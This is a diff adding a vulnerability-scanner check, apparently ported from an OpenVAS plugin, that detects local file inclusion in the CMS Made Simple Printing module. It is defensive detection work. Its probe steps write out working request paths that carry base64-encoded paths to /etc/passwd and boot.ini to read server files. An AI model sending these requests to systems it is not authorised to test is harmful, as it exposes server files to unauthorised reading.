@@ -1,0 +1,112 @@
+# CMS Made Simple <= 1.6.2 — local file inclusion through the Printing module (no CVE)
+#
+# modules/Printing/output.php?url=<base64 of a path> reads the local file whose path is given base64-encoded in the url
+# parameter (/etc/passwd = L2V0Yy9wYXNzd2Q=, c:\boot.ini = YzpcYm9vdC5pbmk=).
+#
+# Detection (QoD 75, category file-read) for the web root, /cmsms and /cms: the url values for /etc/passwd and c:\boot.ini must return a
+# passwd entry (root:...:0:0/1) or the [boot loader] section. Control: the url value of a random absent file must NOT return
+# either, so a server that answers every request with file content is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_cms_made_simple_lfi_vuln.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: 5e90fa06-f718-421c-a8c0-c66abce818a8
+name: "CMS Made Simple Printing module local file inclusion"
+description: |
+  The Printing module of CMS Made Simple reads the file whose base64-encoded path is given in the url request
+  parameter of modules/Printing/output.php, so a remote attacker can read local files of the server.
+
+  The test requests the module with the encoded paths of /etc/passwd and c:\boot.ini and reports the site when the
+  file content comes back, while the same request for a random absent file returns none. Only world-readable files are read; nothing
+  is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [cms-made-simple, cmsms, local-file-inclusion, file-read, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: base64_encode("/etc/noctis-absent-" + rand_hex(5)) }
+    store_as: g
+
+  - id: init-a
+    action: set_var
+    var_name: a
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/cmsms", "/cms"]
+
+  - id: init-b
+    action: set_var
+    var_name: b
+    var_value: {status: 0, body: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {status: 0, body: ""}
+
+  - id: probe-passwd
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/modules/Printing/output.php?url=L2V0Yy9wYXNzd2Q="
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: a
+
+  - id: probe-boot
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/modules/Printing/output.php?url=YzpcYm9vdC5pbmk="
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "a.status > 0"
+    store_as: b
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/modules/Printing/output.php?url={{g.ab}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "a.status > 0"
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let ab = if type_of(a.body) == "string" { a.body } else { "" };
+      let bb = if type_of(b.body) == "string" { b.body } else { "" };
+      let cb = if type_of(c.body) == "string" { c.body } else { "" };
+      let pre = "root:[^:]*:0:[01]:";
+      let hit = (a.status == 200 && egrep(pre, ab) != "") || (b.status == 200 && bb.contains("[boot loader]"));
+      let dirty = egrep(pre, cb) != "" || cb.contains("[boot loader]");
+      #{ hit: hit && c.status > 0 && !dirty, file: if egrep(pre, ab) != "" { "/etc/passwd" } else { "boot.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "CMS Made Simple Printing module local file inclusion"
+        description: "The Printing module returned the content of a local file selected through the url parameter, while the same request for an absent file returned none."
+        remediation: "Upgrade CMS Made Simple and remove or update the Printing module."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/modules/Printing/output.php?url=<encoded path of {{res.file}}> returned the file content"
+      stop: true
